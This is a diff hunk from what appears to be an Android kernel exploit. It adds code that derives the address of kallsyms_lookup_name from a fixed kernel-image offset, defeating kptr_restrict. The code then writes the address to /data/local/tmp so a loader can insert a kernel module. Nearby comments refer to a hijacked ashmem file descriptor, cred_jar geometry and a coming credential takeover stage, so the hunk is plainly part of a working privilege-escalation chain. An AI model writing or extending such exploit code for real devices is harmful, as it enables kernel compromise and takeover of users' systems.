@@ -554,6 +554,25 @@ int try_cfi_stage(void) {
     fsync(1);
   }
 
+  /* Hand the loader the one address a non-exported-symbol-free .ko cannot get
+   * by itself: kallsyms_lookup_name.  kernel.kptr_restrict=2 hides it from
+   * /proc/kallsyms even for uid 0, and the module cannot resolve it because
+   * it is exported-but-the-module-still-needs-the-address. */
+  {
+    const uintptr_t klv = canon_addr(KIMAGE_TEXT_BASE + 0x001023e100ULL);
+    pr_success("klv: kallsyms_lookup_name=%016zx\n", klv);
+    fsync(1);
+    int kf = open("/data/local/tmp/klv.addr", O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+    if (kf >= 0) {
+      char lb[32];
+      int ln = snprintf(lb, sizeof(lb), "%016zx\n", klv);
+      if (ln > 0) {
+        (void)write(kf, lb, (size_t)ln);
+      }
+      close(kf);
+    }
+  }
+
   /* DIAG_READ: live-verify the usercopy switches and cred_jar geometry using
    * the still-hijacked ashmem fd (misc_fops already restored, so exiting here
    * leaves no dangling fops).  Stops before any cred takeover / hvc / pipe. */
